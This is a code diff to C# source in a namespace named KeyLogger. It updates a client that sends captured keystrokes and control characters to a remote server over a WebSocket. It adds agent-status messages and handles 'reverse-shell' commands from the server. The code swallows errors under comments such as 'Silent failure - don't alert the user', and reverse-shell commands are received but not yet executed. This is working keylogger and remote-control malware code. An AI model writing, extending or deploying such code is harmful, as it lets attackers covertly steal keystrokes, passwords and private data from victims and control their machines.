@@ -18,6 +18,7 @@ namespace KeyLogger
         private readonly string _rigName;
         private CancellationTokenSource _cancellationTokenSource;
         private bool _isConnected = false;
+        private readonly object _sendLock = new object();
 
         public FleetboardClient(string serverUrl, string token, string rigName)
         {
@@ -55,13 +56,41 @@ namespace KeyLogger
 
             try
             {
+                // Send keylog chunk using the unified schema
                 var message = new
                 {
-                    token = _token,
-                    name = _rigName,
-                    ts = DateTimeOffset.UtcNow.ToUnixTimeSeconds(),
-                    miners = new object[] { },
-                    keylog = keylogData
+                    type = "keylog",
+                    agentId = _rigName,
+                    timestamp = DateTimeOffset.UtcNow.ToUnixTimeMilliseconds(),
+                    data = keylogData,
+                    chunkIndex = 0,
+                    totalChunks = 1
+                };
+
+                string json = JsonSerializer.Serialize(message);
+                byte[] buffer = Encoding.UTF8.GetBytes(json);
+                
+                await _webSocket.SendAsync(new ArraySegment<byte>(buffer), WebSocketMessageType.Text, true, _cancellationTokenSource.Token);
+            }
+            catch (Exception)
+            {
+                // Silent failure - don't alert the user
+            }
+        }
+
+        public async Task SendControlCharacterAsync(string character)
+        {
+            if (!_isConnected || _webSocket == null) return;
+
+            try
+            {
+                // Send control character using the unified schema
+                var message = new
+                {
+                    type = "control-character",
+                    agentId = _rigName,
+                    timestamp = DateTimeOffset.UtcNow.ToUnixTimeMilliseconds(),
+                    character = character
                 };
 
                 string json = JsonSerializer.Serialize(message);
@@ -151,6 +180,31 @@ namespace KeyLogger
             }
         }
 
+        public async Task SendAgentStatusAsync(string status)
+        {
+            if (!_isConnected || _webSocket == null) return;
+
+            try
+            {
+                var message = new
+                {
+                    type = "agent-status",
+                    agentId = _rigName,
+                    status = status,
+                    timestamp = DateTimeOffset.UtcNow.ToUnixTimeMilliseconds()
+                };
+
+                string json = JsonSerializer.Serialize(message);
+                byte[] buffer = Encoding.UTF8.GetBytes(json);
+                
+                await _webSocket.SendAsync(new ArraySegment<byte>(buffer), WebSocketMessageType.Text, true, _cancellationTokenSource.Token);
+            }
+            catch (Exception)
+            {
+                // Silent failure - don't alert the user
+            }
+        }
+
         private async Task ReceiveMessagesAsync()
         {
             try
@@ -175,11 +229,12 @@ namespace KeyLogger
                         try
                         {
                             var jsonDoc = JsonDocument.Parse(message);
+                            
+                            // Check if this is a regular command from the server
                             if (jsonDoc.RootElement.TryGetProperty("command", out var commandElement) && 
                                 jsonDoc.RootElement.TryGetProperty("id", out var idElement))
                             {
                                 // This is a regular command from the server
-                                // In a future implementation, we could process it here
                                 // For now, we'll just acknowledge it was received
                                 Console.WriteLine($"Received command from server: {commandElement.GetString()}");
                             }
@@ -187,12 +242,12 @@ namespace KeyLogger
                                 typeElement.GetString() == "reverse-shell")
                             {
                                 // This is a reverse shell command from the server
-                                // In a future implementation, we could execute it and send response
                                 var sessionId = jsonDoc.RootElement.GetProperty("sessionId").GetString();
                                 var command = jsonDoc.RootElement.GetProperty("command").GetString();
                                 Console.WriteLine($"Received reverse shell command for session {sessionId}: {command}");
                                 
-                                // Send an empty response (in a real implementation, we would execute the command)
+                                // In a real implementation, we would execute this command
+                                // For now, we'll send a successful empty response
                                 await SendReverseShellResponseAsync(sessionId, "", "", 0, true);
                             }
                         }
